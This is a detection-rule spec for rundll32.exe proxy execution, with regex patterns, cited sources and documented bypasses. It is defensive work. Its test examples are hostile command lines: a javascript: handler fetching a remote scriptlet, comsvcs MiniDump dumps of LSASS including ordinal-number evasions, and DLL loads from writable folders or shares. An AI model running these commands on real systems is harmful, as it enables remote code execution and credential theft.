@@ -1,0 +1,305 @@
+# Behaviour spec: rundll32.exe used as a signed proxy to run code. rasd certify proves the rule fires on every
+# event of each variant, or prints one that slips past (docs/CERTIFY.md). Patterns are Python regular
+# expressions matched in full; {i:text} is text with each ASCII letter in either case.
+behaviour: >-
+  rundll32.exe, under its own name or a copy's, is started to run code for someone else: a script through a
+  protocol handler, a DLL from a place any user can write or straight from a share, an export of a Windows
+  library that starts another program or opens whatever path it is handed, the MiniDump export of comsvcs.dll,
+  or with no argument at all as a host to inject into.
+
+sources:
+  - id: attack-rundll32
+    title: MITRE ATT&CK T1218.011, System Binary Proxy Execution - Rundll32 (script handlers, exports by ordinal, Control_RunDLL, DLLs from user-writable folders)
+    url: https://attack.mitre.org/techniques/T1218/011/
+  - id: lolbas-rundll32
+    title: LOLBAS, Rundll32.exe (script protocol handlers, a DLL from a share, shell32 and url.dll handlers, a COM class by its identifier with -sta)
+    url: https://lolbas-project.github.io/lolbas/Binaries/Rundll32/
+  - id: launchinfsection
+    title: Microsoft Learn, LaunchINFSection function (advpack.dll launches a section of an .inf file and can be called with Rundll32.exe from the command line)
+    url: https://learn.microsoft.com/en-us/previous-versions/windows/internet-explorer/ie-developer/platform-apis/gg441316(v=vs.85)
+  - id: installhinfsection
+    title: Microsoft Learn, InstallHinfSection function (an entry point of setupapi.dll that runs a section of an .inf file through Rundll32.exe)
+    url: https://learn.microsoft.com/windows/win32/api/setupapi/nf-setupapi-installhinfsectiona
+  - id: inf-sct
+    title: bohops, Leveraging INF-SCT Fetch & Execute Techniques For Bypass, Evasion, & Persistence (2018) - InstallHinfSection of setupapi.dll and LaunchINFSection of advpack.dll launch a script component named in an INF file
+    url: https://bohops.com/2018/02/26/leveraging-inf-sct-fetch-execute-techniques-for-bypass-evasion-persistence/
+  - id: splunk-inf-exports
+    title: Splunk Threat Research, Windows Application Whitelisting Bypass Attempt via Rundll32 (advpack, ieadvpack, syssetup and setupapi with LaunchINFSection, InstallHinfSection and SetupInfObjectInstallAction)
+    url: https://research.splunk.com/endpoint/1ef5dab0-e1f1-495d-a272-d134583c10b1/
+  - id: com-sta
+    title: bohops, Abusing the COM Registry Structure - CLSID, LocalServer32, & InprocServer32 (2018) - rundll32.exe -sta {CLSID}, or /sta, loads the binary a class identifier refers to
+    url: https://bohops.com/2018/06/28/abusing-com-registry-structure-clsid-localserver32-inprocserver32/
+  - id: writable-windows-folders
+    title: api0cradle, UltimateAppLockerByPassList - Generic AppLocker bypasses (folders under Windows that ordinary users can write by default)
+    url: https://github.com/api0cradle/UltimateAppLockerByPassList/blob/master/Generic-AppLockerbypasses.md
+  - id: comsvcs-renamed
+    title: Elastic Security, Potential Credential Access via Renamed COM+ Services DLL (a renamed COMSVCS.DLL gets past detections that read the command line; the image-load record keeps its original name)
+    url: https://www.elastic.co/guide/en/security/current/potential-credential-access-via-renamed-com-services-dll.html
+  - id: short-names
+    title: Microsoft Learn, Naming Files, Paths, and Namespaces - Short vs. Long Names (a long name also has an 8.3 alias with a tilde and a digit, and either opens the file)
+    url: https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file
+
+define:
+  rundll: '.*\\{i:rundll32.exe}'
+  any: '[\s\S]*'
+  sep: '[\\/]'
+  dll: '(?:{i:.dll})?'
+  # between a library's name and its export: a comma or blanks, a quote on either side
+  to: '"?[\s,]+"?'
+  # a name the rule reads as a whole word, anywhere in the command line
+  left: '(?:{any}\W)?'
+  right: '(?:\W{any})?'
+  # an INF only an administrator writes: the path handed to LaunchINFSection starts under Program Files or in
+  # the Windows INF store and holds no dot before its .inf, so it cannot step up to a parent folder. Case is
+  # read as the shadow's own pattern reads it.
+  installed: '{any}(?i:LaunchINFSection(?:Ex)?\s+"?[a-z]:\\(?:Program Files(?: \(x86\))?|Windows\\INF)\\[^.,"]*\.inf"?\s*(?:,{any})?)'
+
+variants:
+  - name: A script through a protocol handler
+    why: >-
+      rundll32 handed javascript: or vbscript: loads mshtml and runs the script that follows through
+      RunHTMLApplication, with no file on the host [attack-rundll32, lolbas-rundll32].
+    sources: [attack-rundll32, lolbas-rundll32]
+    event:
+      Image: '{rundll}'
+      CommandLine: '{any}(?:{i:javascript:}|{i:vbscript:}|{i:RunHTMLApplication}){any}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";document.write();GetObject("script:http://10.0.0.5/x.sct")'
+      - Image: 'C:\Windows\SysWOW64\rundll32.exe'
+        CommandLine: 'rundll32 vbscript:"\..\mshtml,RunHTMLApplication "+String(CreateObject("WScript.Shell").Run("calc.exe"),0)'
+
+  - name: A DLL in a folder any user can write
+    why: >-
+      The library is loaded from AppData, ProgramData, the Public profile, the Windows temporary folder or a
+      Downloads folder, where an ordinary user can put a file [attack-rundll32]. Windows takes either
+      separator in the path.
+    sources: [attack-rundll32]
+    event:
+      Image: '{rundll}'
+      CommandLine: '{any}{sep}(?:{i:AppData}|{i:ProgramData}|{i:Users}{sep}{i:Public}|{i:Windows}{sep}{i:Temp}|{i:Downloads}){sep}{any}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe C:\Users\Public\update.dll,Start'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: '"C:\Windows\System32\rundll32.exe" C:/ProgramData/x.dll,#1'
+
+  - name: The MiniDump export of comsvcs.dll by its name
+    why: The MiniDump export of comsvcs.dll writes the memory of a process, LSASS among them, to a file [attack-rundll32].
+    sources: [attack-rundll32]
+    event:
+      Image: '{rundll}'
+      CommandLine: {match: ['{any}{i:comsvcs}{any}', '{any}{i:minidump}{any}']}
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 624 C:\Windows\Tasks\l.dmp full'
+
+  - name: The MiniDump export of comsvcs.dll by its number
+    why: >-
+      An export can be named by its number [attack-rundll32], and MiniDump is the 24th of comsvcs.dll. rundll32
+      keeps the low 16 bits of the number and ignores whatever follows its digits: on a lab host #24x, #24.5,
+      #+24x, #65560x, #131096, #16777240, #4294967320, #-65512 and #-4294967272 each wrote the dump that #24
+      writes, and #240 wrote none (purple/evasion_board/azure-20261211-rundll32). No list of numbers holds them
+      all, so the rule reads any number after # beside comsvcs.
+    sources: [attack-rundll32]
+    event:
+      Image: '{rundll}'
+      CommandLine: {match: ['{any}{i:comsvcs}{any}', '{any}#[+-]?[0-9]{any}']}
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe C:\Windows\System32\comsvcs.dll #24 624 C:\Windows\Tasks\l.dmp full'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32 comsvcs.dll,#+0000024 624 l.dmp full'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32 comsvcs.dll,#-4294967272 624 l.dmp full'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32 comsvcs.dll,#24x 624 l.dmp full'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32 comsvcs.dll,#131096 624 l.dmp full'
+
+  - name: rundll32 with no argument
+    why: A rundll32 that was given nothing to load does nothing of its own; it is started that way as a host for code injected into it [attack-rundll32].
+    sources: [attack-rundll32]
+    event:
+      Image: '{rundll}'
+      CommandLine: '{any}{i:rundll32}(?:{i:.exe})?"?\s*'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'C:\Windows\System32\rundll32.exe'
+      - Image: 'C:\Windows\SysWOW64\rundll32.exe'
+        CommandLine: '"C:\Windows\SysWOW64\rundll32.exe" '
+
+  - name: An export that starts another program
+    why: >-
+      RouteTheCall of zipfldr.dll, RegisterOCX of advpack.dll and LaunchApplication of pcwutl.dll start the
+      program or load the library they are handed [lolbas-rundll32].
+    sources: [lolbas-rundll32]
+    event:
+      Image: '{rundll}'
+      CommandLine: '{left}(?:{i:zipfldr}{dll}{to}{i:RouteTheCall}|{i:advpack}{dll}{to}{i:RegisterOCX}|{i:pcwutl}{dll}{to}{i:LaunchApplication}){right}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe zipfldr.dll,RouteTheCall C:\Windows\Tasks\p.exe'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe advpack.dll,RegisterOCX C:\Windows\Tasks\p.dll'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32 pcwutl,LaunchApplication C:\Windows\Tasks\p.exe'
+
+  - name: A shell handler handed a path or a URL
+    why: >-
+      ShellExec_RunDLL of shell32.dll and FileProtocolHandler and OpenURL of url.dll pass whatever they are
+      given to the shell, which opens it with the program registered for it [lolbas-rundll32].
+    sources: [lolbas-rundll32]
+    event:
+      Image: '{rundll}'
+      CommandLine: '{left}(?:{i:shell32}{dll}{to}{i:ShellExec_RunDLL}[AaWw]?|{i:url}{dll}{to}(?:{i:FileProtocolHandler}|{i:OpenURL})){right}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe shell32.dll,ShellExec_RunDLL C:\Windows\Tasks\p.exe'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32 url.dll,FileProtocolHandler file:///C:/Windows/Tasks/p.hta'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe url.dll,OpenURL C:\Windows\Tasks\p.url'
+
+  - name: A DLL straight from a share
+    why: The library is named by a UNC path and loaded over SMB or WebDAV without being copied to the host first [lolbas-rundll32].
+    sources: [lolbas-rundll32]
+    event:
+      Image: '{rundll}'
+      CommandLine: '{any}{i:rundll32}(?:{i:.exe})?"?[\s,]+"?\\\\[^\\\s"]+\\{any}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe \\10.0.0.5\share\x.dll,Start'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: '"C:\Windows\System32\rundll32.exe" "\\files01\tools\x.dll",Run'
+
+  - name: A DLL in the root of a user's profile
+    why: A library, control panel item or OCX sits directly in a profile folder, where its owner can write and nothing is installed [attack-rundll32].
+    sources: [attack-rundll32]
+    event:
+      Image: '{rundll}'
+      CommandLine: '{any}{sep}{i:Users}{sep}[^\\/"]+{sep}[^\\/",]+\.(?:{i:dll}|{i:cpl}|{i:ocx}){right}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe C:\Users\bob\x.dll,Start'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe shell32.dll,Control_RunDLL C:\Users\bob\panel.cpl'
+
+  - name: A copy of rundll32 under another name
+    why: >-
+      A copy of rundll32.exe under another file name keeps the name it was built with in its version
+      resource, which the process record carries as OriginalFileName [attack-rundll32].
+    sources: [attack-rundll32]
+    event:
+      OriginalFileName: '{i:RUNDLL32.EXE}'
+      CommandLine: '{any}(?:{i:javascript:}|{i:vbscript:}|{i:RunHTMLApplication}){any}'
+    examples:
+      - Image: 'C:\Windows\Tasks\svch.exe'
+        OriginalFileName: 'RUNDLL32.EXE'
+        CommandLine: 'svch.exe javascript:"\..\mshtml,RunHTMLApplication ";close()'
+
+  - name: An INF section run through a setup export
+    expect: bypass
+    why: >-
+      LaunchINFSection of advpack.dll and of ieadvpack.dll, InstallHinfSection of setupapi.dll and
+      SetupInfObjectInstallAction of syssetup.dll run a section of an INF file [launchinfsection,
+      installhinfsection], and a section can name a script component to fetch and run or a command to start
+      [inf-sct, splunk-inf-exports].
+    reason: >-
+      The rule names three exports that start a program and none of the four that run an INF section: a
+      product's own setup installs its INF this way from Program Files, and Windows from its INF store.
+    fix: >-
+      Read these exports unless the path handed to LaunchINFSection starts under Program Files or in the
+      Windows INF store and holds no dot before its .inf. Only an administrator writes there.
+    sources: [launchinfsection, installhinfsection, inf-sct, splunk-inf-exports]
+    event:
+      Image: '{rundll}'
+      CommandLine:
+        match: '{left}(?:(?:{i:advpack}|{i:ieadvpack}){dll}{to}{i:LaunchINFSection}|{i:setupapi}{dll}{to}{i:InstallHinfSection}|{i:syssetup}{dll}{to}{i:SetupInfObjectInstallAction}){right}'
+        not: '{installed}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe advpack.dll,LaunchINFSection C:\Windows\Tasks\t.inf,DefaultInstall_SingleUser,1,'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe ieadvpack.dll,LaunchINFSection C:\Windows\Tasks\t.inf,,1,'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe setupapi.dll,InstallHinfSection DefaultInstall 128 C:\Windows\Tasks\t.inf'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe syssetup.dll,SetupInfObjectInstallAction DefaultInstall 128 C:\Windows\Tasks\t.inf'
+
+  - name: A DLL in a Windows folder users can write
+    expect: bypass
+    why: >-
+      A few folders under Windows let an ordinary user create files: Tasks, tracing, Registration\CRMLog and
+      System32\spool\drivers\color among them [writable-windows-folders]. A library dropped there is loaded
+      like one from the Public profile.
+    reason: The rule names five folders a user can write and these are not among them.
+    fix: Read these folders too. Nothing loads a library from them in ordinary work.
+    sources: [writable-windows-folders]
+    event:
+      Image: '{rundll}'
+      CommandLine: '{any}{sep}{i:Windows}{sep}(?:{i:Tasks}|{i:tracing}|{i:Registration}{sep}{i:CRMLog}|{i:System32}{sep}{i:spool}{sep}{i:drivers}{sep}{i:color}){sep}{any}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe C:\Windows\Tasks\x.dll,Start'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe C:\Windows\System32\spool\drivers\color\x.dll,Start'
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32 C:/Windows/tracing/x.dll,#1'
+
+  - name: A COM class started by its identifier
+    expect: bypass
+    why: >-
+      rundll32 -sta, or /sta, followed by a class identifier or a programmatic identifier loads the binary
+      registered for that class; a class registered or hijacked under the user's own hive runs with no DLL
+      path on the command line [com-sta, lolbas-rundll32].
+    reason: The command line names no library, no export and no folder; the rule reads all three and nothing else.
+    fix: Read the switch itself. Windows does not start its own classes this way.
+    sources: [com-sta, lolbas-rundll32]
+    event:
+      Image: '{rundll}'
+      CommandLine: '{any}{i:rundll32}(?:{i:.exe})?"?\s+[-/]{i:sta}\s+\S{any}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe -sta {fcc2867c-69ea-4d85-8058-7c214e611c97}'
+      - Image: 'C:\Windows\SysWOW64\rundll32.exe'
+        CommandLine: '"C:\Windows\SysWOW64\rundll32.exe" /sta Scripting.Dictionary'
+
+  - name: A copy of comsvcs.dll under another name
+    expect: bypass
+    why: >-
+      The library is copied under another name and its MiniDump export called from the copy, by name or by
+      number, so that the command line no longer holds the word a detection reads [comsvcs-renamed].
+    reason: The rule knows the library by its name on the command line, and a copy's name is the caller's.
+    fix: >-
+      Nothing on the command line tells a copy from any other library. The copy's original name is in the
+      image-load record (Sysmon event 7), and the dump's read of LSASS in the access record that
+      T1003.001_lsass_memory_access reads.
+    sources: [comsvcs-renamed]
+    event:
+      Image: '{rundll}'
+      CommandLine:
+        match: '{any}{i:.dll}{to}(?:{i:MiniDump}|#[+-]?[0-9]+\S*)\s+[0-9]+\s+\S+\s+{i:full}'
+        not: '{any}{i:comsvcs}{any}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe C:\Intel\c.dll,#24 624 C:\Intel\l.dmp full'
+
+  - name: ProgramData by its 8.3 short name
+    expect: bypass
+    why: >-
+      A folder with a long name also answers to an 8.3 alias [short-names]: ProgramData is PROGRA~ and a digit
+      the volume gave it, and a path through the alias loads the same file.
+    reason: The rule reads the folders any user can write by their long names.
+    fix: >-
+      Program Files answers to the same letters with another digit, so the text cannot tell a folder users
+      write from one they cannot. Read any alias in a path handed to rundll32: a person and a current
+      installer write long names, an old installer that writes Program Files short is the price, and a
+      shadow carries it.
+    sources: [short-names]
+    event:
+      Image: '{rundll}'
+      CommandLine: '{any}{sep}{i:PROGRA~}[0-9]{sep}{any}'
+    examples:
+      - Image: 'C:\Windows\System32\rundll32.exe'
+        CommandLine: 'rundll32.exe C:\PROGRA~3\wu.dll,DllMain'
